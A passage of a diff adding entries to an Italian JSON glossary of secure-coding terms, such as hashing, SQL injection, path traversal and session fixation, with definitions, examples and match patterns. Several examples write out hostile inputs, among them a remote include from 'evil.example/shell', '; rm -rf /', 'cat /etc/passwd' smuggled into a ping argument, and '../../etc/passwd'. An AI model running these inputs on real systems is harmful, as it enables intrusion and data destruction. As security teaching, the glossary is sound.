+     "html": "<p>Un insieme di pratiche che garantiscono che l'applicazione gestisca gli errori in modo sicuro ed esegua un'adeguata registrazione degli eventi.</p>",
+     "match": [
+      "gestione degli errori e (?:la )?registrazione(?: \\(log\\))?",
+      "gestione degli errori e logging",
+      "gestione degli errori e dei log",
+      "error handling and logging"
+     ]
+    },
+    {
+     "slug": "file-management",
+     "name": "Gestione dei file",
+     "html": "<p>Un insieme di controlli che riguardano l'interazione tra il codice e gli altri file di sistema.</p>",
+     "match": [
+      "gestione dei file",
+      "gestione dei files",
+      "file management"
+     ]
+    },
+    {
+     "slug": "memory-management",
+     "name": "Gestione della memoria",
+     "html": "<p>Un insieme di controlli che riguardano l&rsquo;uso della memoria e dei buffer.</p>",
+     "match": [
+      "gestione della memoria"
+     ]
+    },
+    {
+     "slug": "cryptographic-key-management",
+     "name": "Gestione delle chiavi crittografiche",
+     "html": "<p>La policy e il processo che regolano come le chiavi vengono generate, memorizzate, distribuite, ruotate, revocate e distrutte.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Le chiavi risiedono in un KMS, un HSM o un vault &mdash; mai nel controllo del codice sorgente né accanto ai dati che proteggono. Usare chiavi separate per ciascuno scopo, ruotarle secondo una pianificazione (ad esempio annuale) e documentare chi può usarle o esportarle.</div>",
+     "match": [
+      "chiav[ei] crittografic\\w+",
+      "gestione delle chiavi",
+      "cryptographic keys?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "session-management",
+     "name": "Gestione delle sessioni",
+     "html": "<p>Un insieme di controlli che contribuiscono a garantire che le applicazioni web gestiscano le sessioni HTTP in modo sicuro.</p><p>Non esporre gli identificativi di sessione in URL, messaggi di errore o log. Gli identificativi di sessione dovrebbero trovarsi solo nell&rsquo;header cookie HTTP. Ad esempio, non passare gli identificativi di sessione come parametri GET</p>",
+     "match": [
+      "gestione (?:standard )?(?:della|delle) session[ei]",
+      "gestione delle sessioni",
+      "gestione della sessione"
+     ]
+    },
+    {
+     "slug": "hashing",
+     "name": "Hashing",
+     "html": "<p>Una funzione a senso unico che trasforma qualsiasi input in un digest di lunghezza fissa. Lo stesso input produce sempre lo stesso digest, ma dal digest non è possibile recuperare l'input. Usato per la memorizzazione delle password, i controlli di integrità e le firme.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>SHA-256(\"hello\")\n= 2cf24dba5fb0a30e26e83b2ac5b9e29e1b161e5c1fa7425e73043362938b9824\n\nPython:  hashlib.sha256(data).hexdigest()</code></pre>Per le password usare un algoritmo lento e con salt (Argon2id, scrypt, bcrypt, PBKDF2) &mdash; non SHA-256 semplice o MD5, che possono essere provati miliardi di volte al secondo.</div>",
+     "match": [
+      "funzion[ei] di hash",
+      "hash(?:es|ing)?",
+      "hashing",
+      "hash function"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "referer-header",
+     "name": "Header Referer",
+     "html": "<p>Un header HTTP (l&rsquo;ortografia storica ha una &ldquo;r&rdquo; in meno) con cui il browser indica la pagina che conteneva il collegamento alla richiesta corrente.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Referer: https://shop.example/account?token=abc123    -&gt; espone il token al sito esterno a cui si rimanda</code></pre>I client non browser possono inviare qualsiasi valore, quindi non pu&ograve; mai essere l&rsquo;unico controllo di autorizzazione.</div>",
+     "match": [
+      "header Referer",
+      "intestazione Referer",
+      "referer"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "https",
+     "name": "HTTPS",
+     "html": "<p>HTTP trasportato all'interno di una connessione cifrata con TLS, che garantisce riservatezza, integrità e autenticazione del server.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>https://example.com/login          (cifrato)\nhttp://example.com/login           (leggibile e modificabile da chiunque si trovi sul percorso)\n\nStrict-Transport-Security: max-age=31536000; includeSubDomains</code></pre>L'header HSTS indica ai browser di usare solo HTTPS, così una pagina non passa mai alternativamente da HTTP a HTTPS.</div>",
+     "match": [
+      "HTTPS"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "session-identifier",
+     "name": "Identificativo di sessione",
+     "html": "<p>Un valore inviato dal client a ogni richiesta affinch&eacute; il server possa riconoscere una sessione in corso. Chiunque lo possieda pu&ograve; agire come quell&rsquo;utente, quindi deve essere non indovinabile e mantenuto segreto.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Corretto:  Set-Cookie: sid=9f3a...(128 bit casuali); Secure; HttpOnly; SameSite=Lax\nErrato:    https://shop.example/account?sid=1234   (finisce nei log, nella cronologia, nel Referer)</code></pre></div>",
+     "match": [
+      "identificativ[oi] di sessione",
+      "token di sessione",
+      "ID di sessione"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "impact",
+     "name": "Impatto",
+     "html": "<p>Una misura dell'effetto negativo per il business che deriva dal verificarsi di un evento indesiderato; quale sarebbe il risultato dello sfruttamento di una vulnerabilità.</p>",
+     "match": [
+      "impatt[oi]",
+      "impact"
+     ]
+    },
+    {
+     "slug": "dynamic-include-execution",
+     "name": "Inclusione / esecuzione dinamica",
+     "html": "<p>Funzioni che caricano o eseguono codice scelto a run time, come <code>include</code>, <code>eval</code> o <code>exec</code>. Se i dati dell'utente le raggiungono, è l'utente a scegliere il codice che viene eseguito.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>PHP:   include($_GET['page'] . '.php');   // ?page=http://evil.example/shell\nJS:    eval(userInput)\nPython: exec(userInput)</code></pre></div>",
+     "match": [
+      "funzion[ei] di (?:inclusione|esecuzione) dinamic[ao]",
+      "(?:inclusione|esecuzione) dinamic[ao]",
+      "dynamic (?:include|execution) functions?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "hazardous-input",
+     "name": "Input pericoloso",
+     "html": "<p>Input che può cambiare il significato di un comando, di una query o di un documento una volta che raggiunge un interprete come un database, una shell, un browser o un file system.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>' OR '1'='1          SQL\n&lt;script&gt;alert(1)&lt;/script&gt;   HTML\n; rm -rf /           shell\n../../etc/passwd     percorso di file\n%00                  terminatore di stringa</code></pre>Se tale input deve essere accettato (un forum che consente snippet di codice), mantenerlo, ma aggiungere controlli: codifica contestuale dell'output, query parametrizzate, limiti di lunghezza.</div>",
+     "match": [
+      "input potenzialmente pericolos[oi]",
+      "input pericolos[oi]",
+      "dati di input pericolosi",
+      "hazardous input"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "integrity",
+     "name": "Integrità",
+     "html": "<p>La garanzia che le informazioni siano accurate, complete e valide e non siano state alterate da un'azione non autorizzata.</p>",
+     "match": [
+      "integrità",
+      "integrity"
+     ]
+    },
+    {
+     "slug": "rate-limiting",
+     "name": "Limitazione della frequenza",
+     "html": "<p>Restringere la frequenza con cui un attore pu&ograve; eseguire un&rsquo;azione in una finestra temporale.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Login: 5 tentativi al minuto per account e IP. API: 100 chiamate al minuto per chiave, con risposta <code>429 Too Many Requests</code> e <code>Retry-After</code>. Impostarla al di sopra di ci&ograve; di cui hanno bisogno gli utenti reali.</div>",
+     "match": [
+      "limitare il numero di transazioni",
+      "limitazione (?:della frequenza|delle richieste)",
+      "rate limiting"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "log-injection",
+     "name": "Log injection",
+     "html": "<p>Scrivere in un log dati non attendibili senza neutralizzarli, in modo che un aggressore possa falsificare le voci o attaccare ci&ograve; che visualizza il log.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>username = \"bob\\nINFO Login ok user=admin\"     -&gt; seconda riga di log falsificata\nusername = \"&lt;script&gt;...&lt;/script&gt;\"              -&gt; XSS in un visualizzatore di log basato sul web</code></pre>Codificare le interruzioni di riga e il markup prima di scrivere o visualizzare.</div>",
+     "match": [],
+     "extended": true
+    },
+    {
+     "slug": "password-length",
+     "name": "Lunghezza delle password",
+     "html": "<p>Requisiti di lunghezza delle password stabiliti da policy o normativa. Otto caratteri &egrave; un valore comunemente usato, ma 16 &egrave; meglio, oppure valutare l&rsquo;uso di passphrase composte da pi&ugrave; parole</p>",
+     "match": [
+      "lunghezza delle password",
+      "lunghezza della password",
+      "lunghezza minima della password"
+     ]
+    },
+    {
+     "slug": "meta-characters",
+     "name": "Metacaratteri",
+     "html": "<p>Caratteri che hanno un significato speciale per un interprete. Se non sottoposti a escape, trasformano i dati in istruzioni.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>SQL     '  --  ;  %\nShell   ;  |  &amp;  $  `  &gt;  &lt;\nHTML    &lt;  &gt;  &amp;  \"  '\nLDAP    *  (  )  \\  /</code></pre>Per trattarli come dati, usare query parametrizzate o codificarli per il contesto di destinazione.</div>",
+     "match": [
+      "meta-?caratter[ei]",
+      "caratteri speciali"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "http-methods",
+     "name": "Metodi HTTP",
+     "html": "<p>I verbi di HTTP come GET, POST, PUT, DELETE, OPTIONS e TRACE. Ogni endpoint dovrebbe accettare solo quelli di cui ha bisogno.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>GET  /search?q=cats      sola lettura, i parametri compaiono negli URL, nei log e nella cronologia\nPOST /login               le credenziali vanno nel corpo, non nell'URL\nTRACE / OPTIONS           disabilitare salvo necessità</code></pre>Rispondere con <code>405 Method Not Allowed</code> e <code>Allow: GET, POST</code> per tutto il resto.</div>",
+     "match": [
+      "metod[oi] HTTP",
+      "HTTP (?:methods?|GET|POST)",
+      "richieste? HTTP (?:GET|POST)",
+      "(?:GET|POST) HTTP"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "mitigate",
+     "name": "Mitigare",
+     "html": "<p>Azioni intraprese per ridurre la gravit&agrave; di una vulnerabilit&agrave;. Possono includere l&rsquo;eliminazione della vulnerabilit&agrave;, il rendere pi&ugrave; difficile il suo sfruttamento o la riduzione dell&rsquo;impatto negativo di uno sfruttamento riuscito.</p>",
+     "match": [
+      "mitigar\\w*",
+      "mitigazion\\w+",
+      "mitigat\\w+"
+     ]
+    },
+    {
+     "slug": "monitoring",
+     "name": "Monitoraggio",
+     "html": "<p>Osservare continuamente i log e gli eventi di sistema in modo che attacchi e malfunzionamenti vengano notati e gestiti, e non solo registrati.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Regole di allerta:\n  > 50 accessi falliti su account diversi in 10 min   (password spraying)\n  ruolo admin assegnato al di fuori di una finestra di modifica\n  raffica di risposte 403 da un singolo IP</code></pre>I log vengono inviati a un sistema centrale (SIEM) in cui regole e dashboard segnalano l&rsquo;allerta a una persona.</div>",
+     "match": [
+      "monitoraggio"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "os-command-injection",
+     "name": "OS command injection",
+     "html": "<p>Input pericoloso che finisce in un comando eseguito dalla shell del sistema operativo.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Vulnerabile:  os.system(\"ping -c 1 \" + host)\n              host = \"8.8.8.8; cat /etc/passwd\"\n\nSicuro:       subprocess.run([\"ping\", \"-c\", \"1\", host], shell=False)   # dopo aver validato host</code></pre></div>",
+     "match": [
+      "comand[oi] (?:del )?sistema operativo",
+      "comand[oi] di sistema operativo",
+      "shell dei comandi",
+      "comand[oi] shell"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "default-password",
+     "name": "Password predefinita",
+     "html": "<p>Credenziali fornite con un prodotto o impostate dal fornitore e pubblicate nel suo manuale.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Coppie ben note comprendono <code>admin/admin</code>, <code>postgres/postgres</code> e un account <code>sa</code> con password vuota. Cambiarle o disabilitarle prima che il sistema sia raggiungibile.</div>",
+     "match": [
+      "password predefinit[ae]",
+      "password di default",
+      "credenziali predefinite",
+      "default passwords?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "password-spraying",
+     "name": "Password spraying",
+     "html": "<p>Provare una singola password comune su molti account. Poich&eacute; ciascun account registra un solo fallimento, il blocco per singolo account non si attiva.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Un aggressore prova <code>Spring2025!</code> una sola volta su 10.000 nomi utente. Lo si rileva correlando molti accessi falliti su account diversi provenienti da un&rsquo;unica origine, o con la stessa password.</div>",
+     "match": [
+      "attacchi contro più account utente",
+      "attacchi contro più account",
+      "password spraying"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "path-traversal",
+     "name": "Path traversal",
+     "html": "<p>Usare sequenze come <code>../</code> in un nome di file per uscire dalla directory prevista.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>/download?file=../../etc/passwd\nSoluzione: /download?id=3   -&gt; il server associa 3 a un percorso predefinito\noppure risolvere il percorso e verificare che inizi ancora con la directory di base.</code></pre></div>",
+     "match": [
+      "percors[oi] (?:di )?file",
+      "percors[oi] dei file",
+      "percorsi di directory"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "cryptographic-practices",
+     "name": "Pratiche crittografiche",
+     "html": "<p>Un insieme di controlli che garantiscono che le operazioni crittografiche all'interno dell'applicazione siano gestite in modo sicuro.</p>",
+     "match": [
+      "pratiche crittografiche",
+      "pratica crittografica",
+      "cryptographic practices"
+     ]
+    },
+    {
+     "slug": "general-coding-practices",
+     "name": "Pratiche generali di codifica",
+     "html": "<p>Un insieme di controlli che riguardano pratiche di codifica che non rientrano facilmente in altre categorie.</p>",
+     "match": [
+      "pratiche generali di codifica",
+      "pratica generale di codifica",
+      "general coding practices"
+     ]
+    },
+    {
+     "slug": "least-privilege",
+     "name": "Privilegio minimo",
+     "html": "<p>Concedere a ogni utente, processo e account solo l&rsquo;accesso necessario al proprio compito, e nulla di pi&ugrave;.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Il login al database dell&rsquo;applicazione web pu&ograve; eseguire <code>SELECT/INSERT/UPDATE</code> sulle proprie tabelle, ma non <code>DROP TABLE</code>, e non pu&ograve; accedere ad altri schemi. Il web server viene eseguito come utente senza privilegi, mai come root.</div>",
+     "match": [
+      "livello di privilegio più basso(?: possibile)?",
+      "livello più basso (?:possibile )?di privilegi?",
+      "privilegio minimo",
+      "privilegi minimi",
+      "minimo privilegio"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "data-protection",
+     "name": "Protezione dei dati",
+     "html": "<p>Un insieme di controlli che aiutano a garantire che il software gestisca in modo sicuro la memorizzazione delle informazioni.</p>",
+     "match": [
+      "protezione dei dati",
+      "protezione del dato",
+      "data protection"
+     ]
+    },
+    {
+     "slug": "parameterized-queries-prepared-statements",
+     "name": "Query parametrizzate / prepared statement",
+     "html": "<p>Mantiene separati la query e i dati tramite l&rsquo;uso di segnaposto. La struttura della query viene definita con dei segnaposto, l&rsquo;istruzione SQL viene inviata al database e preparata, e poi il prepared statement viene combinato con i valori dei parametri. Ci&ograve; impedisce che la query venga alterata, perch&eacute; i valori dei parametri vengono combinati con l&rsquo;istruzione compilata, non con una stringa SQL.</p>",
+     "match": [
+      "query parametrizzat[ae]",
+      "interrogazioni parametrizzate",
+      "prepared statements?",
+      "istruzion[ei] preparat[ae]"
+     ]
+    },
+    {
+     "slug": "race-condition",
+     "name": "Race condition",
+     "html": "<p>Un difetto per cui il risultato dipende dalla temporizzazione di operazioni concorrenti. Si corregge con lock, operazioni atomiche o transazioni di database.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Due prelievi da 100 vengono eseguiti contemporaneamente su un saldo di 100: entrambi leggono 100, entrambi riescono.\nSoluzione: SELECT balance FROM acct WHERE id=? FOR UPDATE; -- all'interno di una transazione</code></pre></div>",
+     "match": [
+      "meccanismi? di sincronizzazione",
+      "race conditions?",
+      "condizioni di competizione",
+      "locking",
+      "accessi simultanei"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "dynamic-redirect",
+     "name": "Reindirizzamento dinamico",
+     "html": "<p>Un reindirizzamento la cui destinazione proviene dai dati della richiesta. Se non viene controllato, consente agli attaccanti di inviare le vittime a un sito dall'aspetto identico partendo dal proprio dominio attendibile (open redirect).</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>/login?next=https://evil.example      -&gt; dopo l'accesso l'utente arriva alla pagina dell'attaccante\nSoluzione: accettare solo una chiave o un percorso relativo presente in una allow list, ad esempio next=profile</code></pre></div>",
+     "match": [
+      "reindirizzament[oi] dinamic[oi]",
+      "reindirizzament[oi]",
+      "redirect dinamic[oi]",
+      "dynamic redirects?",
+      "redirects?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "security-requirements",
+     "name": "Requisiti di sicurezza",
+     "html": "<p>Un insieme di requisiti di progettazione e funzionali che contribuiscono a garantire che il software sia sviluppato e distribuito in modo sicuro.</p>",
+     "match": [
+      "requisit[oi] di sicurezza"
+     ]
+    },
+    {
+     "slug": "re-authentication",
+     "name": "Riautenticazione",
+     "html": "<p>Chiedere all&rsquo;utente di dimostrare nuovamente la propria identit&agrave; &mdash; tipicamente con la password o un secondo fattore &mdash; prima di un&rsquo;azione sensibile, anche se ha gi&agrave; effettuato l&rsquo;accesso.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Modifica dell&rsquo;indirizzo e-mail o della password, aggiunta di un beneficiario, trasferimento oltre un limite o eliminazione dell&rsquo;account. Dopo la riautenticazione, emettere anche un nuovo identificativo di sessione.</div>",
+     "match": [
+      "ri-?autentic\\w+",
+      "nuova autenticazione"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "direct-object-reference",
+     "name": "Riferimento diretto a oggetti",
+     "html": "<p>Esporre in una richiesta un identificativo interno (una chiave di database, un nome di file) in modo che gli utenti possano provare altri valori. Il server deve verificare l'autorizzazione per lo specifico oggetto.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>/invoice?id=1042   -&gt;  cambiandolo in 1043 si legge la fattura di qualcun altro\nSoluzione: verificare che la fattura 1043 appartenga all'utente autenticato prima di restituirla.</code></pre></div>",
+     "match": [
+      "riferiment[oi] dirett[oi] (?:a|agli|ad) oggett[oi]",
+      "riferiment[oi] dirett[oi]",
+      "direct object references?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "confidentiality",
+     "name": "Riservatezza",
+     "html": "<p>Garantire che le informazioni siano divulgate solo a parti autorizzate.</p>",
+     "match": [
+      "riservatezza",
+      "confidenzialità",
+      "confidentiality"
+     ]
+    },
+    {
+     "slug": "robots-txt",
+     "name": "robots.txt",
+     "html": "<p>Un file pubblico che indica ai motori di ricerca quali percorsi non indicizzare. &Egrave; una richiesta, non un controllo degli accessi, e rende noti i percorsi che elenca.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Disallow: /admin/        # dice a tutti dove si trova /admin\n\nMeglio: tenere le cartelle non pubbliche sotto un unico genitore neutro\nDisallow: /private/</code></pre>Una protezione reale richiede comunque l&rsquo;autenticazione.</div>",
+     "match": [
+      "robots\\.txt"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "salt",
+     "name": "Salt",
+     "html": "<p>Un valore casuale e univoco mescolato a una password prima dell&rsquo;hashing, in modo che password identiche producano hash diversi e le tabelle precalcolate (rainbow table) siano inutili.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Alice: \"Winter2025!\"  -&gt; $2b$12$qR1m...  (salt A)\nBob:   \"Winter2025!\"  -&gt; $2b$12$Zk8t...  (salt B)\n\nstruttura bcrypt: $2b$ costo $ salt di 22 caratteri + hash di 31 caratteri</code></pre></div>",
+     "match": [
+      "salt",
+      "salted"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "sanitize-data",
+     "name": "Sanificare i dati",
+     "html": "<p>Il processo di rendere sicuri dati potenzialmente dannosi mediante la rimozione, la sostituzione, la codifica o l&rsquo;escape dei caratteri.</p>",
+     "match": [
+      "sanific\\w+",
+      "sanitizz\\w+",
+      "sanitiz\\w+"
+     ]
+    },
+    {
+     "slug": "secret-store",
+     "name": "Secret store",
+     "html": "<p>Un servizio dedicato alla custodia di password, token e chiavi, con controllo degli accessi, auditing e rotazione.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>HashiCorp Vault, AWS Secrets Manager, Azure Key Vault. L&rsquo;applicazione recupera il segreto a run time invece di leggerlo dal codice o da un file di testo in chiaro.</div>",
+     "match": [
+      "secret stores?",
+      "archivio sicuro",
+      "archivi sicuri",
+      "deposito dei segreti"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "segregate",
+     "name": "Separare (segregare)",
+     "html": "<p>Tenere separati componenti, compiti o ambienti, in modo che un difetto o una compromissione di uno non possa raggiungere direttamente l&rsquo;altro.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>La logica di autenticazione risiede in un unico modulo o servizio centrale; l&rsquo;applicazione effettua il reindirizzamento verso di esso e ritorno invece di reimplementare il login in ogni pagina. Allo stesso modo: il codice amministrativo privilegiato in un modulo ed endpoint propri, e le reti di sviluppo isolate dalla produzione.</div>",
+     "match": [
+      "segregar\\w*",
+      "segregazion\\w*",
+      "separar\\w+"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "session-fixation",
+     "name": "Session fixation",
+     "html": "<p>Un attacco in cui l&rsquo;aggressore induce la vittima a usare un identificativo di sessione che l&rsquo;aggressore gi&agrave; conosce. La difesa consiste nell&rsquo;emettere un nuovo identificativo quando i privilegi cambiano, ad es. al login.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>1. L'aggressore invia  https://bank.example/?sid=ATTACKER123\n2. La vittima effettua il login; l'app mantiene sid=ATTACKER123\n3. L'aggressore usa sid=ATTACKER123 ed &egrave; autenticato come la vittima\nSoluzione: scartare la vecchia sessione e creare un nuovo id al login.</code></pre></div>",
+     "match": [],
+     "extended": true
+    },
+    {
+     "slug": "character-set",
+     "name": "Set di caratteri",
+     "html": "<p>La tabella che associa i byte ai caratteri, detta anche codifica dei caratteri. Leggere i dati con il set sbagliato ne cambia silenziosamente il significato.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>La lettera <code>&eacute;</code> corrisponde ai due byte <code>C3 A9</code> in UTF-8 ma al singolo byte <code>E9</code> in ISO-8859-1. Dichiarare il set in modo esplicito, ad esempio <code>Content-Type: text/html; charset=UTF-8</code>.</div>",
+     "match": [
+      "set di caratteri",
+      "codific[ah]e? dei caratteri",
+      "codifica di caratteri",
+      "character (?:sets?|encodings?)"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "database-security",
+     "name": "Sicurezza del database",
+     "html": "<p>Un insieme di controlli che garantiscono che il software interagisca con un database in modo sicuro e che il database sia configurato in modo sicuro.</p>",
+     "match": [
+      "sicurezza del database",
+      "sicurezza dei database",
+      "database security"
+     ]
+    },
+    {
+     "slug": "communication-security",
+     "name": "Sicurezza delle comunicazioni",
+     "html": "<p>Un insieme di controlli che aiutano a garantire che il software gestisca in modo sicuro l'invio e la ricezione delle informazioni.</p>",
+     "match": [
+      "sicurezza delle comunicazioni",
+      "sicurezza della comunicazione",
+      "communication security"
+     ]
+    },
+    {
+     "slug": "system",
+     "name": "Sistema",
+     "html": "<p>Un termine generico che comprende i sistemi operativi, il web server, i framework applicativi e l&rsquo;infrastruttura correlata.</p>",
+     "match": []
+    },
+    {
+     "slug": "trusted-system",
+     "name": "Sistema attendibile",
+     "html": "<p>Un sistema sotto il proprio controllo diretto &mdash; normalmente il server &mdash; in cui un controllo non pu&ograve; essere aggirato da chi usa l&rsquo;applicazione.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Un attributo <code>required</code> o un controllo della lunghezza in JavaScript nel browser sono solo una comodit&agrave;. Un aggressore pu&ograve; saltare la pagina e inviare la richiesta direttamente al server con <code>curl</code>, quindi il server deve ripetere ogni controllo.</div>",
+     "match": [
+      "sistem[ai] attendibil[ei]"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "sql-injection",
+     "name": "SQL injection",
+     "html": "<p>Input pericoloso che modifica la struttura di una query di database perch&eacute; &egrave; stato concatenato nel testo SQL.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Vulnerabile:  \"SELECT * FROM users WHERE name = '\" + name + \"'\"\n              name = ' OR '1'='1   -&gt;  restituisce tutti gli utenti\n\nSicuro:       cursor.execute(\"SELECT * FROM users WHERE name = %s\", (name,))</code></pre></div>",
+     "match": [
+      "SQL(?: injection)?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "non-executable-stack",
+     "name": "Stack non eseguibile",
+     "html": "<p>Una protezione della memoria (spesso chiamata NX o DEP) che impedisce alla CPU di eseguire codice situato nello stack, bloccando la classica iniezione di shellcode.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Su Linux compilare con <code>-z noexecstack</code> (impostazione predefinita nelle toolchain moderne) e verificare con <code>readelf -lW app | grep GNU_STACK</code> &mdash; i flag devono riportare <code>RW</code>, non <code>RWE</code>.</div>",
+     "match": [
+      "stack non eseguibil[ei]",
+      "non-executable stacks?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "stack-trace",
+     "name": "Stack trace",
+     "html": "<p>L&rsquo;elenco delle chiamate di funzione mostrato quando un programma va in crash. Utile agli sviluppatori, ma rivela a un aggressore nomi di classi, percorsi di file, versioni delle librerie e talvolta SQL.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>L'utente vede:   \"Qualcosa &egrave; andato storto. Riferimento: 7F3A-91\"\nIl log contiene: 7F3A-91  NullPointerException at com.shop.Dao.find(Dao.java:88) ...</code></pre></div>",
+     "match": [
+      "stack trace"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "stored-procedures",
+     "name": "Stored procedure",
+     "html": "<p>Routine con nome conservate nel database. All&rsquo;applicazione viene concesso il permesso di eseguirle ma nessun permesso diretto sulle tabelle.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>GRANT EXECUTE ON get_order TO app_user;     -- app_user non ha SELECT su orders\nCALL get_order(?);</code></pre>Avvertenza: una procedura che costruisce internamente stringhe SQL &egrave; comunque soggetta a injection.</div>",
+     "match": [
+      "stored procedures?",
+      "procedure memorizzate"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "connection-string",
+     "name": "Stringa di connessione",
+     "html": "<p>Il testo che un'applicazione usa per connettersi a un database o a un servizio, spesso comprensivo di host, nome del database e credenziali.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Errato:     Server=db1;Database=app;User Id=app;Password=Summer2025   (nel codice sorgente)\nCorretto:   leggerla da un file di configurazione cifrato o da un secret store all'avvio</code></pre></div>",
+     "match": [
+      "string[ahe] di connessione",
+      "stringhe di connessione",
+      "connection strings?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "null-termination",
+     "name": "Terminazione NULL",
+     "html": "<p>Le stringhe C terminano con un byte zero (<code>\\0</code>). Le funzioni che copiano un numero fisso di byte potrebbero non aggiungerlo, quindi le successive funzioni sulle stringhe leggono oltre la fine.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>char dst[4];\nstrncpy(dst, \"ABCDEFG\", sizeof dst);   // nessun terminatore scritto\ndst[sizeof dst - 1] = '\\0';            // aggiungerlo esplicitamente</code></pre></div>",
+     "match": [
+      "terminazion\\w+ NULL",
+      "terminatore NULL",
+      "NULL terminat\\w*"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "session-inactivity-timeout",
+     "name": "Timeout di inattività della sessione",
+     "html": "<p>Il tempo di inattivit&agrave; dopo il quale una sessione viene terminata automaticamente. Limita la finestra in cui una sessione lasciata incustodita o rubata pu&ograve; essere abusata. Un timeout assoluto &egrave; un limite distinto che si applica anche alle sessioni attive.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Console bancaria o di amministrazione: 2&ndash;5 minuti di inattivit&agrave;. Sito a basso rischio: 15&ndash;30 minuti di inattivit&agrave;. Ogni richiesta azzera il timer di inattivit&agrave;; indipendentemente da ci&ograve;, imporre un nuovo login dopo ad es. 8 ore.</div>",
+     "match": [
+      "timeout di inattività(?: della sessione)?",
+      "inattività della sessione",
+      "timeout (?:della|di) sessione"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "strongly-typed",
+     "name": "Tipizzazione forte",
+     "html": "<p>Associare un valore a uno specifico tipo di dato in modo che tutto ci&ograve; che non rientra in quel tipo venga rifiutato invece di essere interpretato.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>stmt.setInt(1, id);   // \"1 OR 1=1\" non pu&ograve; essere associato come intero -&gt; errore, non query</code></pre></div>",
+     "match": [
+      "tipizzazione forte",
+      "fortemente tipizzat\\w+"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "tls",
+     "name": "TLS",
+     "html": "<p>Transport Layer Security, il protocollo alla base di HTTPS (successore di SSL). Cifra la connessione e dimostra l&rsquo;identit&agrave; del server con un certificato.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Consentire solo TLS 1.2 e 1.3. Il certificato deve essere non scaduto e corrispondere al nome host &mdash; un certificato per <code>www.example.com</code> servito su <code>api.example.com</code> &egrave; un errore. Codice come <code>requests.get(url, verify=False)</code> vanifica silenziosamente TLS.</div>",
+     "match": [
+      "TLS"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "transaction",
+     "name": "Transazione",
